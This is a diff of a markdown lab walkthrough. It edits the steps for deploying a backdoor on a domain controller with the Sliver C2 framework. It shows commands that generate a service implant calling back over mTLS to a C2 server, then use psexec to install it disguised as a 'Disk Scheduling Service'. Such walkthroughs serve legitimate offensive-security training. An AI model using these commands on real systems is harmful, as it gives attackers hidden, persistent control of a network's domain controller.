@@ -317,15 +317,13 @@ The file is huge because I put the output of every command in the list in. There
 
 ### 2.3. Impact by Deploying a Backdoor
 
-We will be deploying a Windows Service as a backdoor on AD01.
+We will be deploying a Windows Service as a backdoor on **AD01**.
 
 First, we generate a Windows service as an implant with ```profiles new --format service --skip-symbols --mtls 10.0.5.110 win-service```
 
-If you don't have a sliver session with AD01 yet, set one up with ```imp1.exe``` or something
- 
-![image](https://github.com/user-attachments/assets/e64ade5d-78fa-40cc-b4f6-87d27a4ec034)
+We will be deploying this attack from **wks01** so you must have a session with a **domain administrator** on **wks01** to authenticate to **ad01**
 
-Then we generate an infected windows service with ```profiles new --format service --skip-symbols --mtls 10.0.5.110 win-service``` (if you're in a session, you need to leave it first) (also, use your own sliver-server's ip instead of this one)
+We generate an infected windows service with ```profiles new --format service --skip-symbols --mtls 10.0.5.110 win-service``` (if you're in a session, you need to leave it first) (also, use your own sliver-server's ip instead of this one)
 
 Go back into the session, and run ```psexec -b C:\\Windows\\System32 -d 'Disk Scheduling Service' -s DskSch.exe -p win-service 10.0.5.5``` to deploy the infected service
 
